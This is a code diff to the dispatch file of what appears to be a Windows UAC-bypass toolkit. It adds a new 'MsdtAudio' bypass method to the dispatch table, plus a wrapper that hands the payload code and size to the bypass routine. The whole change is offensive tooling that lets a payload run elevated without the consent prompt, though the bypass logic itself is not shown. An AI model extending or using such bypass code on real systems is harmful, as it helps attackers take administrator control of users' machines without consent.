@@ -4,9 +4,9 @@
 *
 *  TITLE:       METHODS.C
 *
-*  VERSION:     3.71
+*  VERSION:     3.72
 *
-*  DATE:        23 Jul 2026
+*  DATE:        14 Dec 2026
 *
 *  UAC bypass dispatch.
 *
@@ -46,6 +46,7 @@ UCM_API(MethodProtocolHijack);
 UCM_API(MethodPca);
 UCM_API(MethodCurVer);
 UCM_API(MethodMsdt);
+UCM_API(MethodMsdtAudio);
 UCM_API(MethodDotNetSerial);
 UCM_API(MethodVFServerTaskSched);
 UCM_API(MethodVFServerDiagProf);
@@ -105,7 +106,8 @@ UCM_API_DISPATCH_ENTRY ucmMethodsDispatchTable[] = {
     { UacMethodCleanMgrAdmin,       MethodCleanMgrAdmin, { NT_WIN10_21H2, MAXDWORD }, FUBUKI_ID, FALSE, TRUE, TRUE },
     { UacMethodUnifiedConsent,      MethodUnifiedConsent, { NT_WIN10_21H2, MAXDWORD }, FUBUKI_ID, FALSE, TRUE, TRUE },
     { UacMethodTabTip,              MethodTabTip, { NT_WIN8_BLUE, MAXDWORD }, FUBUKI_ID, FALSE, TRUE, TRUE },
-    { UacMethodNarrator,            MethodNarrator, { NT_WIN10_REDSTONE5, MAXDWORD }, FUBUKI_ID, FALSE, TRUE, TRUE }
+    { UacMethodNarrator,            MethodNarrator, { NT_WIN10_REDSTONE5, MAXDWORD }, FUBUKI_ID, FALSE, TRUE, TRUE },
+    { UacMethodMsdtAudio,           MethodMsdtAudio,{ NT_WIN10_THRESHOLD1, MAXDWORD }, FUBUKI32_ID, FALSE, FALSE, TRUE }
 };
 
 /*
@@ -862,6 +864,13 @@ UCM_API(MethodCurVer)
 UCM_API(MethodMsdt)
 {
     return ucmMsdtMethod(
+        Parameter->PayloadCode,
+        Parameter->PayloadSize);
+}
+
+UCM_API(MethodMsdtAudio)
+{
+    return ucmMsdtAudioMethod(
         Parameter->PayloadCode,
         Parameter->PayloadSize);
 }
